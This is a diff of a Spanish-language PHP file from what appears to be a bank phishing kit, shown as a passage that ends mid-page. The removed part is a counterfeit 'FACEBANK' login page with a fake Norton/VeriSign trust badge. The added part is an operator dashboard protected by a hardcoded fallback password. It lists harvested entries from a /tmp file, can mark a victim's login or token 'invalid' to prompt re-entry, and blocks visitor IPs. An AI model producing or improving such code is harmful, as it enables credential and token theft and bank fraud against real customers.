@@ -1,416 +1,889 @@
 <?php
-// Iniciamos sesión de forma segura
 session_start();
 
-header('Cache-Control: no-cache, no-store, must-revalidate, max-age=0');
-header('Pragma: no-cache');
-header('Expires: 0');
+$usuario_admin = getenv('ADMIN_USER') ?: "admi";
+$clave_admin   = getenv('ADMIN_PASS') ?: "supremolider";
 
-if (!isset($_SESSION['regenerado'])) {
-    session_regenerate_id(true);
-    $_SESSION['regenerado'] = true;
+$timeout = 7200;
+if (isset($_SESSION['autenticado']) && isset($_SESSION['ultimo_acceso'])) {
+    if (time() - $_SESSION['ultimo_acceso'] > $timeout) {
+        unset($_SESSION['autenticado']);
+        unset($_SESSION['ultimo_acceso']);
+    }
+}
+if (isset($_SESSION['autenticado'])) {
+    $_SESSION['ultimo_acceso'] = time();
 }
 
-$error_login = false;
-if (isset($_SESSION['error_login']) && $_SESSION['error_login'] === true) {
-    $error_login = true;
-    unset($_SESSION['error_login']);
+$ruta_datos         = "/tmp/datos.txt";
+$ruta_estado_token  = "/tmp/estado_token.txt";
+$ruta_estado_login  = "/tmp/estado_login.txt";
+$archivo_bloqueados = "/tmp/ips_bloqueadas.txt";
+
+foreach ([$ruta_datos, $ruta_estado_token, $ruta_estado_login, $archivo_bloqueados] as $ruta) {
+    if (!file_exists($ruta)) { @file_put_contents($ruta, ""); }
 }
-if (isset($_GET['error']) && $_GET['error'] === 'login') {
-    $error_login = true;
+
+$ips_bloqueadas = [];
+if (file_exists($archivo_bloqueados)) {
+    $ips_bloqueadas = file($archivo_bloqueados, FILE_IGNORE_NEW_LINES | FILE_SKIP_EMPTY_LINES);
 }
+
+if (isset($_GET['accion']) && isset($_SESSION['autenticado'])) {
+    $accion = $_GET['accion'];
+    if ($accion === 'token_invalido') { @file_put_contents($ruta_estado_token, "invalido"); } 
+    elseif ($accion === 'login_invalido') { @file_put_contents($ruta_estado_login, "invalido"); } 
+    elseif ($accion === 'borrar_todo') {
+        @file_put_contents($ruta_datos, "");
+        @file_put_contents($ruta_estado_token, "");
+        @file_put_contents($ruta_estado_login, "");
+    } 
+    elseif ($accion === 'bloquear_ip' && isset($_GET['ip'])) {
+        $ip_a_bloquear = trim($_GET['ip']);
+        if (!in_array($ip_a_bloquear, $ips_bloqueadas)) {
+            $ips_bloqueadas[] = $ip_a_bloquear;
+            @file_put_contents($archivo_bloqueados, implode(PHP_EOL, $ips_bloqueadas) . PHP_EOL, LOCK_EX);
+        }
+    } 
+    elseif ($accion === 'desbloquear_ip' && isset($_GET['ip'])) {
+        $ip_a_liberar = trim($_GET['ip']);
+        $ips_bloqueadas = array_filter($ips_bloqueadas, function($i) use ($ip_a_liberar) { return trim($i) !== $ip_a_liberar; });
+        @file_put_contents($archivo_bloqueados, implode(PHP_EOL, $ips_bloqueadas) . PHP_EOL, LOCK_EX);
+    }
+    header("Location: panel.php");
+    exit();
+}
+
+if (isset($_POST['login_user'])) {
+    if ($_POST['login_user'] === $usuario_admin && $_POST['login_pass'] === $clave_admin) {
+        $_SESSION['autenticado'] = true;
+        $_SESSION['ultimo_acceso'] = time();
+        $_SESSION['reproducir_audio_admin'] = true; 
+    } else {
+        $error = "ACCESO DENEGADO";
+    }
+}
+
+if (isset($_GET['logout'])) {
+    unset($_SESSION['autenticado']);
+    unset($_SESSION['ultimo_acceso']);
+    header("Location: panel.php");
+    exit();
+}
+
+if (isset($_GET['ajax_datos']) && isset($_SESSION['autenticado'])) {
+    header('Content-Type: application/json; charset=utf-8');
+    header('Cache-Control: no-cache, no-store, must-revalidate, max-age=0');
+    header('Pragma: no-cache');
+    header('Expires: 0');
+    $lineas = [];
+    if (file_exists($ruta_datos)) {
+        $lineas = (array)@file($ruta_datos, FILE_IGNORE_NEW_LINES | FILE_SKIP_EMPTY_LINES);
+    }
+    echo json_encode([
+        'total' => count($lineas),
+        'lineas' => array_values($lineas),
+        'bloqueados' => array_values($ips_bloqueadas)
+    ]);
+    exit();
+}
+
+if (!isset($_SESSION['autenticado'])):
 ?>
 <!DOCTYPE html>
 <html lang="es">
 <head>
-    <meta charset="UTF-8">
-    <title>FACEBANK - Online Banking</title>
-    <meta name="viewport" content="width=device-width, initial-scale=1">
-    <meta name="robots" content="noindex, nofollow" />
+<meta charset="UTF-8">
+<title>ACCESO RESTRINGIDO - SISTEMA 3100</title>
+<link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@400;700;900&family=Share+Tech+Mono&display=swap" rel="stylesheet">
+<style>
+    * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Share Tech Mono', 'Courier New', monospace; }
     
-    <!-- FAVICON SVG -->
-    <link rel="icon" type="image/svg+xml" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'%3E%3Crect x='0' y='0' width='48' height='48' fill='%2300A9A5'/%3E%3Crect x='52' y='0' width='48' height='48' fill='%2300A9A5'/%3E%3Crect x='0' y='52' width='48' height='48' fill='%2300A9A5'/%3E%3Crect x='52' y='52' width='48' height='48' fill='%2380D4D2'/%3E%3C/svg%3E">
+    body { 
+        background-color: #050000;
+        background-image: url('dragon.jpeg');
+        background-size: cover;
+        background-position: center;
+        background-attachment: fixed;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        height: 100vh;
+        position: relative;
+        overflow: hidden;
+    }
     
-    <link href="https://fonts.googleapis.com/css2?family=Poppins:wght@300;400;500;600;700;800&display=swap" rel="stylesheet">
-    <style>
-        :root {
-            --bg-left: #ffffff;
-            --text-primary: #333333;
-            --text-secondary: #666666;
-            --text-label: #2c2c2c;
-            --accent-teal: #00A9A5;
-            --accent-teal-hover: #008f8b;
-            --input-border: #e5e7eb;
-            --input-shadow: 0 1px 2px rgba(0, 0, 0, 0.03);
-            --bg-right: #0B1B2B;
-        }
+    body::before {
+        content: '';
+        position: absolute;
+        inset: 0;
+        background: 
+            radial-gradient(circle at 50% 50%, rgba(255, 0, 51, 0.18), transparent 60%),
+            linear-gradient(135deg, rgba(5, 0, 0, 0.94), rgba(26, 0, 10, 0.92));
+        z-index: 1;
+    }
+    
+    body::after {
+        content: '';
+        position: absolute;
+        inset: 0;
+        background: repeating-linear-gradient(0deg, transparent, transparent 2px, rgba(255, 0, 51, 0.05) 2px, rgba(255, 0, 51, 0.05) 4px);
+        z-index: 2;
+        pointer-events: none;
+    }
+    
+    .login-box {
+        position: relative;
+        z-index: 10;
+        background: rgba(10, 0, 5, 0.9);
+        padding: 50px 40px;
+        border-radius: 4px;
+        width: 400px;
+        text-align: center;
+        border: 1px solid rgba(255, 0, 51, 0.6);
+        box-shadow: 
+            0 0 30px rgba(255, 0, 51, 0.5),
+            inset 0 0 40px rgba(255, 0, 51, 0.08);
+        clip-path: polygon(0 15px, 15px 0, calc(100% - 15px) 0, 100% 15px, 100% calc(100% - 15px), calc(100% - 15px) 100%, 15px 100%, 0 calc(100% - 15px));
+    }
+    
+    .login-box::before {
+        content: '◢ SYSTEM ACCESS ◣';
+        position: absolute;
+        top: -12px;
+        left: 50%;
+        transform: translateX(-50%);
+        background: #050000;
+        color: #ff0033;
+        font-family: 'Orbitron', sans-serif;
+        font-size: 11px;
+        font-weight: 700;
+        letter-spacing: 3px;
+        padding: 0 12px;
+        text-shadow: 0 0 10px #ff0033;
+    }
+    
+    .login-box h3 { 
+        color: #ff0033;
+        margin-bottom: 30px;
+        font-family: 'Orbitron', sans-serif;
+        font-weight: 900;
+        font-size: 20px;
+        letter-spacing: 4px;
+        text-shadow: 0 0 15px rgba(255, 0, 51, 0.9), 0 0 30px rgba(255, 0, 51, 0.5);
+    }
+    
+    .login-box input { 
+        width: 100%;
+        padding: 15px;
+        margin: 12px 0;
+        background: rgba(255, 0, 51, 0.05);
+        border: 1px solid rgba(255, 0, 51, 0.4);
+        border-radius: 2px;
+        color: #ffcccc;
+        font-size: 14px;
+        outline: none;
+        font-family: 'Share Tech Mono', monospace;
+        letter-spacing: 1px;
+        transition: all 0.3s;
+    }
+    
+    .login-box input::placeholder { color: #663333; letter-spacing: 2px; }
+    
+    .login-box input:focus {
+        border-color: #ff0033;
+        box-shadow: 0 0 20px rgba(255, 0, 51, 0.6), inset 0 0 20px rgba(255, 0, 51, 0.1);
+        background: rgba(255, 0, 51, 0.1);
+    }
+    
+    .login-box button { 
+        width: 100%;
+        padding: 15px;
+        margin-top: 15px;
+        background: linear-gradient(135deg, #ff0033, #cc0022);
+        color: #fff;
+        border: none;
+        border-radius: 2px;
+        font-family: 'Orbitron', sans-serif;
+        font-weight: 700;
+        cursor: pointer;
+        font-size: 14px;
+        letter-spacing: 4px;
+        transition: all 0.3s;
+        box-shadow: 0 0 20px rgba(255, 0, 51, 0.7);
+        clip-path: polygon(8px 0, 100% 0, 100% calc(100% - 8px), calc(100% - 8px) 100%, 0 100%, 0 8px);
+    }
+    
+    .login-box button:hover { 
+        background: linear-gradient(135deg, #ff1a4d, #ff0033);
+        box-shadow: 0 0 35px rgba(255, 0, 51, 1);
+        transform: translateY(-2px);
+    }
+    
+    .error { 
+        color: #ff3366;
+        font-size: 12px;
+        margin-bottom: 15px;
+        font-family: 'Orbitron', sans-serif;
+        letter-spacing: 2px;
+        animation: blink 1s infinite;
+    }
+    
+    @keyframes blink {
+        0%, 100% { opacity: 1; }
+        50% { opacity: 0.3; }
+    }
+</style>
+</head>
+<body>
+    <div class="login-box">
+        <h3>ACCESS DENIED</h3>
+        <?php if(isset($error)) echo "<p class='error'>⚠ $error ⚠</p>"; ?>
+        <form method="POST">
+            <input type="text" name="login_user" placeholder="USER_ID" required>
+            <input type="password" name="login_pass" placeholder="ACCESS_KEY" required>
+            <button type="submit">AUTHENTICATE</button>
+        </form>
+    </div>
+</body>
+</html>
+<?php exit(); endif; ?>
 
-        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Poppins', sans-serif; }
-        
-        body {
-            display: flex;
-            min-height: 100vh;
-            background-color: var(--bg-left);
-            overflow-x: hidden;
-        }
-
-        .left-panel {
-            flex: 0 0 33%;
-            display: flex;
-            flex-direction: column;
-            justify-content: center;
-            padding: 45px 45px;
-            background-color: var(--bg-left);
-            color: var(--text-primary);
-            z-index: 2;
-        }
-
-        .brand-logo {
-            display: flex;
-            align-items: center;
-            margin-bottom: 28px;
-        }
-
-        .brand-logo img {
-            width: 400px;
-            max-width: 100%;
-            height: auto;
-            display: block;
-            object-fit: contain;
-        }
-
-        .left-panel h1 { 
-            font-size: 19px;
-            margin-bottom: 22px;
-            font-weight: 300;
-            color: var(--text-secondary);
-            letter-spacing: 0.2px;
-            white-space: nowrap;
-        }
-
-        .security-alert {
-            display: flex;
-            align-items: flex-start;
-            gap: 10px;
-            background: #E0F7FA;
-            border-left: 3px solid var(--accent-teal);
-            padding: 12px 14px;
-            border-radius: 4px;
-            font-size: 12.5px;
-            color: #006064;
-            margin-bottom: 26px;
-            line-height: 1.5;
-        }
-
-        .security-alert svg { flex-shrink: 0; margin-top: 2px; }
-
-        .form-checkbox {
-            display: flex;
-            align-items: center;
-            gap: 8px;
-            margin-bottom: 20px;
-            font-size: 13px;
-            color: var(--text-secondary);
-        }
-        .form-checkbox input[type="checkbox"] {
-            width: 15px;
-            height: 15px;
-            cursor: pointer;
-        }
-
-        .form-group { margin-bottom: 18px; position: relative; }
-        
-        .label-row {
-            display: flex;
-            justify-content: space-between;
-            align-items: center;
-            margin-bottom: 7px;
-        }
-
-        .form-group label {
-            font-size: 12px;
-            font-weight: 600;
-            color: var(--text-label);
-            text-transform: uppercase;
-            letter-spacing: 0.8px;
-            display: block;
-        }
-
-        .helper-link {
-            font-size: 12px;
-            font-weight: 500;
-            color: var(--accent-teal);
-            text-decoration: none;
-            transition: color 0.2s;
-        }
-        .helper-link:hover {
-            color: var(--accent-teal-hover);
-            text-decoration: underline;
-        }
-
-        .input-wrapper { position: relative; width: 100%; }
-
-        .form-group input {
-            width: 100%;
-            padding: 13px 14px;
-            background: #ffffff;
-            border: 1px solid var(--input-border);
-            border-radius: 4px;
-            color: var(--text-primary);
-            font-size: 14px;
-            font-weight: 400;
-            outline: none;
-            transition: border-color 0.3s, box-shadow 0.3s;
-            box-shadow: var(--input-shadow);
-        }
-
-        .form-group input:hover { border-color: #d1d5db; }
-
-        .form-group input:focus { 
-            border-color: var(--accent-teal); 
-            box-shadow: 0 0 0 3px rgba(0, 169, 165, 0.08);
-        }
-
-        .form-group input::placeholder { color: #9ca3af; font-weight: 300; }
-
-        .password-input { padding-left: 40px; }
-
-        .lock-icon {
-            position: absolute;
-            left: 14px;
-            top: 50%;
-            transform: translateY(-50%);
-            width: 16px;
-            height: 16px;
-            color: #b0b5bd;
-            pointer-events: none;
-        }
-
-        .toggle-password {
-            display: flex;
-            align-items: center;
-            justify-content: flex-end;
-            gap: 6px;
-            margin-top: 8px;
-            font-size: 13px;
-            color: var(--accent-teal);
-            cursor: pointer;
-            font-weight: 500;
-            user-select: none;
-            transition: color 0.2s;
-        }
-        .toggle-password:hover { 
-            color: var(--accent-teal-hover);
-            text-decoration: underline; 
-        }
-
-        .toggle-password svg { width: 18px; height: 18px; flex-shrink: 0; }
-
-        .buttons-container { display: flex; gap: 12px; margin-top: 22px; }
-
-        .btn {
-            padding: 13px 16px;
-            border-radius: 4px;
-            font-size: 14px;
-            font-weight: 600;
-            cursor: pointer;
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            gap: 6px;
-            transition: all 0.3s;
-        }
-
-        .btn-register {
-            flex: 1.15;
-            background: var(--accent-teal);
-            border: none;
-            color: #ffffff;
-        }
-        .btn-register:hover { background: var(--accent-teal-hover); }
-
-        .btn-login {
-            flex: 1;
-            background: #f5f5f5;
-            border: 1px solid var(--input-border);
-            color: var(--text-primary);
-        }
-        .btn-login:hover { background: #e8e8e8; }
-
-        .trust-badges {
-            margin-top: 30px;
-            display: flex;
-            align-items: center;
-            justify-content: center;
-        }
-
-        .trust-badges img {
-            max-width: 290px;
-            height: auto;
-            object-fit: contain;
-            display: block;
-        }
-
-        /* --- PANEL DERECHO CON FONDO DRAGON.JPEG --- */
-        .right-panel {
-            flex: 1;
-            background-color: var(--bg-right);
-            background-image: url('dragon.jpeg');  /* ← FONDO DRAGON */
-            background-size: cover;
-            background-position: center;
-            background-repeat: no-repeat;
-            position: relative;
-        }
-
-        @media (max-width: 900px) {
-            body { flex-direction: column; }
-            .left-panel { flex: 1; padding: 40px 24px; }
-            .right-panel { display: none; }
-            
-            .brand-logo img { width: 340px; }
-            .left-panel h1 { font-size: 17px; white-space: normal; }
-            .trust-badges img { max-width: 240px; }
-        }
-
-        @media (max-width: 400px) {
-            .left-panel { padding: 30px 18px; }
-            .brand-logo img { width: 290px; }
-            .left-panel h1 { font-size: 16px; }
-            .trust-badges img { max-width: 220px; }
-        }
-    </style>
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<title>NEURAL COMMAND CENTER - 3100</title>
+<link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@400;700;900&family=Share+Tech+Mono&display=swap" rel="stylesheet">
+<style>
+    :root {
+        --neon-red: #ff0033;
+        --neon-red-bright: #ff1a4d;
+        --neon-red-dark: #cc0022;
+        --dark-1: #050000;
+        --dark-2: #0f0005;
+        --dark-3: #1a000a;
+        --panel-bg: rgba(15, 0, 5, 0.88);
+        --panel-border: rgba(255, 0, 51, 0.4);
+        --text-primary: #ffcccc;
+        --text-secondary: #ff6666;
+        --text-dim: #aa4444;
+    }
+    
+    * { box-sizing: border-box; font-family: 'Share Tech Mono', 'Courier New', monospace; }
+    
+    body {
+        margin: 0;
+        padding: 20px;
+        min-height: 100vh;
+        background-color: var(--dark-1);
+        background-image: url('dragon.jpeg');
+        background-size: cover;
+        background-position: center;
+        background-attachment: fixed;
+        background-repeat: no-repeat;
+        position: relative;
+        color: var(--text-primary);
+    }
+    
+    body::before {
+        content: '';
+        position: fixed;
+        inset: 0;
+        background: 
+            radial-gradient(circle at 15% 15%, rgba(255, 0, 51, 0.18), transparent 45%),
+            radial-gradient(circle at 85% 85%, rgba(255, 0, 51, 0.15), transparent 45%),
+            linear-gradient(135deg, rgba(5, 0, 0, 0.93), rgba(26, 0, 10, 0.9));
+        pointer-events: none;
+        z-index: 0;
+    }
+    
+    body::after {
+        content: '';
+        position: fixed;
+        inset: 0;
+        background: repeating-linear-gradient(
+            0deg,
+            transparent,
+            transparent 2px,
+            rgba(255, 0, 51, 0.04) 2px,
+            rgba(255, 0, 51, 0.04) 4px
+        );
+        pointer-events: none;
+        z-index: 1;
+    }
+    
+    /* --- HEADER --- */
+    .header { 
+        position: relative;
+        z-index: 2;
+        display: flex;
+        justify-content: space-between;
+        align-items: center;
+        background: var(--panel-bg);
+        padding: 18px 25px;
+        border-radius: 2px;
+        border: 1px solid var(--panel-border);
+        box-shadow: 0 0 25px rgba(255, 0, 51, 0.3), inset 0 0 30px rgba(255, 0, 51, 0.05);
+        flex-wrap: wrap;
+        gap: 10px;
+        backdrop-filter: blur(8px);
+        clip-path: polygon(0 10px, 10px 0, calc(100% - 10px) 0, 100% 10px, 100% calc(100% - 10px), calc(100% - 10px) 100%, 10px 100%, 0 calc(100% - 10px));
+    }
+    
+    .header h2 { 
+        font-family: 'Orbitron', sans-serif;
+        font-size: 18px;
+        margin: 0;
+        color: var(--neon-red);
+        font-weight: 900;
+        letter-spacing: 4px;
+        text-shadow: 0 0 10px var(--neon-red), 0 0 20px rgba(255, 0, 51, 0.5);
+    }
+    
+    /* --- DASHBOARD STATS --- */
+    .stats-grid {
+        position: relative;
+        z-index: 2;
+        display: grid;
+        grid-template-columns: repeat(auto-fit, minmax(220px, 1fr));
+        gap: 15px;
+        margin-top: 20px;
+    }
+    
+    .stat-card {
+        background: var(--panel-bg);
+        border-radius: 2px;
+        padding: 20px;
+        box-shadow: 0 0 20px rgba(255, 0, 51, 0.25), inset 0 0 20px rgba(255, 0, 51, 0.05);
+        display: flex;
+        align-items: center;
+        gap: 15px;
+        border: 1px solid var(--panel-border);
+        border-left: 3px solid var(--neon-red);
+        position: relative;
+        transition: all 0.3s;
+        clip-path: polygon(0 8px, 8px 0, 100% 0, 100% calc(100% - 8px), calc(100% - 8px) 100%, 0 100%);
+    }
+    
+    .stat-card:hover {
+        box-shadow: 0 0 35px rgba(255, 0, 51, 0.6);
+        transform: translateY(-2px);
+    }
+    
+    .stat-card.blue { border-left-color: #ff1a4d; }
+    .stat-card.orange { border-left-color: #ff3366; }
+    .stat-card.red { border-left-color: #ff0033; }
+    
+    .stat-icon {
+        font-size: 30px;
+        width: 55px;
+        height: 55px;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        border-radius: 2px;
+        background: rgba(255, 0, 51, 0.15);
+        border: 1px solid rgba(255, 0, 51, 0.4);
+        flex-shrink: 0;
+        color: var(--neon-red);
+        text-shadow: 0 0 15px var(--neon-red);
+    }
+    
+    .stat-info { flex: 1; }
+    
+    .stat-value { 
+        font-family: 'Orbitron', sans-serif;
+        font-size: 28px;
+        font-weight: 900;
+        color: var(--neon-red);
+        line-height: 1;
+        text-shadow: 0 0 15px rgba(255, 0, 51, 0.8);
+    }
+    
+    .stat-label { 
+        font-size: 10px;
+        color: var(--text-secondary);
+        text-transform: uppercase;
+        letter-spacing: 2px;
+        margin-top: 6px;
+        font-family: 'Orbitron', sans-serif;
+        font-weight: 700;
+    }
+    
+    /* --- IPS PANEL --- */
+    .ips-panel {
+        position: relative;
+        z-index: 2;
+        margin-top: 20px;
+        background: var(--panel-bg);
+        border-radius: 2px;
+        border: 1px solid var(--panel-border);
+        box-shadow: 0 0 20px rgba(255, 0, 51, 0.25);
+        overflow: hidden;
+        backdrop-filter: blur(8px);
+    }
+    
+    .ips-header {
+        padding: 15px 20px;
+        background: linear-gradient(135deg, rgba(255, 0, 51, 0.15), rgba(255, 0, 51, 0.05));
+        border-bottom: 1px solid var(--panel-border);
+        display: flex;
+        justify-content: space-between;
+        align-items: center;
+    }
+    
+    .ips-header h3 { 
+        margin: 0;
+        font-family: 'Orbitron', sans-serif;
+        font-size: 14px;
+        font-weight: 700;
+        color: var(--neon-red);
+        letter-spacing: 3px;
+        text-shadow: 0 0 10px rgba(255, 0, 51, 0.7);
+    }
+    
+    .ips-body { padding: 15px 20px; max-height: 250px; overflow-y: auto; }
+    
+    .ip-row {
+        display: flex;
+        justify-content: space-between;
+        align-items: center;
+        padding: 10px 12px;
+        border-bottom: 1px solid rgba(255, 0, 51, 0.15);
+        font-size: 13px;
+        transition: all 0.2s;
+    }
+    
+    .ip-row:hover { background: rgba(255, 0, 51, 0.08); border-left: 2px solid var(--neon-red); }
+    .ip-row:last-child { border-bottom: none; }
+    
+    .ip-address {
+        font-family: 'Share Tech Mono', monospace;
+        font-weight: 700;
+        color: var(--neon-red);
+        padding: 3px 10px;
+        border-radius: 2px;
+        background: rgba(255, 0, 51, 0.1);
+        border: 1px solid rgba(255, 0, 51, 0.3);
+        text-shadow: 0 0 8px rgba(255, 0, 51, 0.6);
+    }
+    
+    .ip-count {
+        background: var(--neon-red);
+        color: #fff;
+        padding: 3px 12px;
+        border-radius: 12px;
+        font-size: 11px;
+        font-weight: 700;
+        font-family: 'Orbitron', sans-serif;
+        box-shadow: 0 0 12px rgba(255, 0, 51, 0.8);
+    }
+    
+    .ip-bloqueada {
+        background: #cc0000;
+        color: #fff;
+        padding: 2px 8px;
+        border-radius: 2px;
+        font-size: 10px;
+        margin-left: 6px;
+        font-weight: 700;
+        font-family: 'Orbitron', sans-serif;
+        letter-spacing: 1px;
+        animation: pulse 1.5s infinite;
+    }
+    
+    @keyframes pulse {
+        0%, 100% { box-shadow: 0 0 5px #cc0000; }
+        50% { box-shadow: 0 0 20px #ff0033, 0 0 30px #ff0033; }
+    }
+    
+    .empty-state { text-align: center; color: var(--text-dim); padding: 25px; font-size: 13px; letter-spacing: 2px; }
+    
+    /* --- TABLA --- */
+    .table-container { 
+        position: relative;
+        z-index: 2;
+        margin-top: 20px;
+        background: var(--panel-bg);
+        border-radius: 2px;
+        border: 1px solid var(--panel-border);
+        box-shadow: 0 0 20px rgba(255, 0, 51, 0.25);
+        overflow-x: auto;
+        backdrop-filter: blur(8px);
+    }
+    
+    table { width: 100%; border-collapse: collapse; text-align: left; font-size: 13px; }
+    
+    th, td { padding: 12px 15px; border-bottom: 1px solid rgba(255, 0, 51, 0.15); color: var(--text-primary); }
+    
+    th { 
+        background: linear-gradient(135deg, rgba(255, 0, 51, 0.25), rgba(255, 0, 51, 0.1));
+        color: var(--neon-red);
+        text-transform: uppercase;
+        font-family: 'Orbitron', sans-serif;
+        font-size: 10px;
+        font-weight: 700;
+        letter-spacing: 2px;
+        text-shadow: 0 0 8px rgba(255, 0, 51, 0.7);
+        border-bottom: 1px solid var(--neon-red);
+    }
+    
+    tr:hover { background: rgba(255, 0, 51, 0.06); }
+    
+    .btn-accion { 
+        background: var(--neon-red-dark);
+        color: #fff;
+        border: 1px solid var(--neon-red);
+        padding: 6px 10px;
+        border-radius: 2px;
+        cursor: pointer;
+        font-weight: 700;
+        text-decoration: none;
+        display: inline-block;
+        font-size: 10px;
+        margin: 2px;
+        font-family: 'Orbitron', sans-serif;
+        letter-spacing: 1px;
+        text-transform: uppercase;
+        transition: all 0.3s;
+        box-shadow: 0 0 8px rgba(255, 0, 51, 0.4);
+    }
+    
+    .btn-accion:hover { 
+        background: var(--neon-red);
+        box-shadow: 0 0 20px rgba(255, 0, 51, 0.9);
+        transform: translateY(-1px);
+    }
+    
+    .btn-user { background: rgba(255, 0, 51, 0.5); }
+    .btn-block { background: #0a0000; border-color: var(--neon-red); }
+    
+    .btn-borrar { 
+        background: linear-gradient(135deg, #ff0033, #990022);
+        color: #fff;
+        padding: 10px 18px;
+        text-decoration: none;
+        border-radius: 2px;
+        font-family: 'Orbitron', sans-serif;
+        font-weight: 700;
+        font-size: 11px;
+        letter-spacing: 2px;
+        border: 1px solid var(--neon-red);
+        box-shadow: 0 0 15px rgba(255, 0, 51, 0.6);
+        transition: all 0.3s;
+    }
+    .btn-borrar:hover { box-shadow: 0 0 30px rgba(255, 0, 51, 1); }
+    
+    .logout { 
+        background: rgba(255, 0, 51, 0.15);
+        color: var(--neon-red);
+        padding: 10px 18px;
+        text-decoration: none;
+        border-radius: 2px;
+        font-family: 'Orbitron', sans-serif;
+        font-weight: 700;
+        font-size: 11px;
+        letter-spacing: 2px;
+        border: 1px solid var(--neon-red);
+        transition: all 0.3s;
+    }
+    .logout:hover { background: var(--neon-red); color: #fff; box-shadow: 0 0 20px rgba(255, 0, 51, 0.9); }
+    
+    .badge-pend { 
+        color: #ff3366;
+        font-weight: 700;
+        background: rgba(255, 0, 51, 0.15);
+        padding: 3px 10px;
+        border-radius: 2px;
+        font-family: 'Orbitron', sans-serif;
+        font-size: 10px;
+        letter-spacing: 1px;
+        border: 1px solid rgba(255, 0, 51, 0.4);
+        animation: pulse 2s infinite;
+    }
+    
+    .badge-ok { 
+        color: #00ff88;
+        font-weight: 700;
+        background: rgba(0, 255, 136, 0.1);
+        padding: 3px 10px;
+        border-radius: 2px;
+        font-family: 'Orbitron', sans-serif;
+        font-size: 10px;
+        letter-spacing: 1px;
+        border: 1px solid rgba(0, 255, 136, 0.4);
+        box-shadow: 0 0 10px rgba(0, 255, 136, 0.3);
+    }
+    
+    .test-btn { 
+        padding: 10px 14px;
+        color: #fff;
+        border: 1px solid var(--panel-border);
+        border-radius: 2px;
+        cursor: pointer;
+        margin-right: 5px;
+        font-family: 'Orbitron', sans-serif;
+        font-weight: 700;
+        font-size: 11px;
+        letter-spacing: 1px;
+        background: rgba(255, 0, 51, 0.2);
+        transition: all 0.3s;
+    }
+    .test-btn:hover { box-shadow: 0 0 20px rgba(255, 0, 51, 0.8); }
+    
+    #total-conectados {
+        background: var(--neon-red);
+        padding: 5px 14px;
+        border-radius: 2px;
+        font-size: 11px;
+        font-weight: 700;
+        font-family: 'Orbitron', sans-serif;
+        letter-spacing: 2px;
+        box-shadow: 0 0 15px rgba(255, 0, 51, 0.8);
+    }
+</style>
 </head>
 <body>
 
-    <div class="left-panel">
-        <div class="brand-logo">
-            <img src="assets/img/logo2.png" alt="FACEBANK">
-        </div>
-
-        <h1>Bienvenido a tu Online Banking</h1>
-
-        <div class="security-alert">
-            <svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="10"></circle><line x1="12" y1="16" x2="12" y2="12"></line><line x1="12" y1="8" x2="12.01" y2="8"></line></svg>
-            <span>Mantenga segura su cuenta, no comparta sus claves de acceso con nadie.</span>
-        </div>
-
-        <?php if ($error_login): ?>
-            <div style="background: rgba(255,0,0,0.1); border: 1px solid #ff4444; color: #ff4444; padding: 10px; border-radius: 4px; margin-bottom: 20px; font-size: 13px; text-align: center;">
-                Usuario o contraseña incorrectos.
-            </div>
-        <?php endif; ?>
-
-        <form id="loginForm">
-            <div class="form-checkbox">
-                <input type="checkbox" id="tecladoVirtual">
-                <label for="tecladoVirtual" style="text-transform: none; letter-spacing: 0; font-weight: 400; color: #666;">Teclado Virtual</label>
-            </div>
-
-            <div class="form-group">
-                <div class="label-row">
-                    <label for="usuario">USUARIO</label>
-                    <a href="#" class="helper-link">No lo recuerdo</a>
-                </div>
-                <div class="input-wrapper">
-                    <input type="text" id="usuario" name="usuario" placeholder="" autocomplete="off" required>
-                </div>
-            </div>
-
-            <div class="form-group">
-                <div class="label-row">
-                    <label for="contrasena">CONTRASEÑA</label>
-                    <a href="#" class="helper-link">No lo recuerdo</a>
-                </div>
-                <div class="input-wrapper">
-                    <svg class="lock-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
-                        <rect x="3" y="11" width="18" height="11" rx="2" ry="2"></rect>
-                        <path d="M7 11V7a5 5 0 0 1 10 0v4"></path>
-                    </svg>
-                    <input type="password" id="contrasena" name="contrasena" class="password-input" placeholder="" autocomplete="off" required>
-                </div>
-                <div class="toggle-password" onclick="togglePassword()">
-                    <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
-                        <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"></path>
-                        <circle cx="12" cy="12" r="3"></circle>
-                    </svg>
-                    <span id="toggleText">Mostrar contraseña</span>
-                </div>
-            </div>
-
-            <div class="buttons-container">
-                <button type="button" class="btn btn-register">
-                    Regístrese <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><polyline points="9 18 15 12 9 6"></polyline></svg>
-                </button>
-                <button type="submit" class="btn btn-login" id="btnIngresar">
-                    Ingresar <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><polyline points="9 18 15 12 9 6"></polyline></svg>
-                </button>
-            </div>
-        </form>
-
-        <div class="trust-badges">
-            <img src="assets/img/logoinferior.jpeg" alt="Norton Secured - powered by VeriSign">
+    <div class="header">
+        <h2>⬢ NEURAL COMMAND CENTER ⬢</h2>
+        <div>
+            <button onclick="reproducirAudio('admin')" class="test-btn">TEST ADMIN</button>
+            <button onclick="reproducirAudio('login')" class="test-btn">TEST USER</button>
+            <button onclick="reproducirAudio('token')" class="test-btn">TEST TOKEN</button>
+            <a href="panel.php?accion=borrar_todo" class="btn-borrar" onclick="return confirm('¿Borrar todos los registros?');">🗑️ PURGE ALL</a>
+            <a href="panel.php?logout=true" class="logout" style="margin-left: 5px;">DISCONNECT</a>
         </div>
     </div>
 
-    <div class="right-panel"></div>
+    <div class="stats-grid">
+        <div class="stat-card">
+            <div class="stat-icon">◉</div>
+            <div class="stat-info">
+                <div class="stat-value" id="stat-usuarios">0</div>
